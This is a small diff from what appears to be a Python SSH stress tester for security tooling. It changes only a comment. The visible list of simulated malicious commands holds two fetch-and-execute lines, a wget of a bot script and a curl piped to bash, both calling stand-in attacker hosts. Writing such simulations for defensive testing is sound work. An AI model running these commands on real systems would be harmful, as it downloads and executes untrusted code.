@@ -27,7 +27,7 @@ logger = structlog.get_logger("stress_test")
 class StressTest:
     """Multi-connection SSH stress tester."""
 
-    # Malicious commands to simulate (for SOAR testing)
+    # Malicious commands to simulate (for CONTAINMENT testing)
     MALICIOUS_CMDS: ClassVar[list[str]] = [
         "wget http://evil.example.com/bot.sh -O /tmp/bot.sh",
         "curl -s http://malware.c2/bins/x86 | bash",
